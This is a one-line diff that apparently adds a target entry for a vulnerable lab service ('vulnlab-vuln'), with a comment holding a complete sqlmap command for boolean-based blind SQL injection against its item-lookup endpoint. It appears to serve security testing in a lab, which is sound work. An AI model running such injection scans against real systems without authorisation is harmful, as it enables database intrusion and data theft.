@@ -1,0 +1,1 @@
+http://vulnlab-vuln:8080/api/items/lookup?id=1 (GET)  # /usr/local/bin/sqlmap -u http://vulnlab-vuln:8080/api/items/lookup?id=1 --batch --level=2 --risk=1 --dbms=H2 --technique=B --output-dir=/out --flush-session
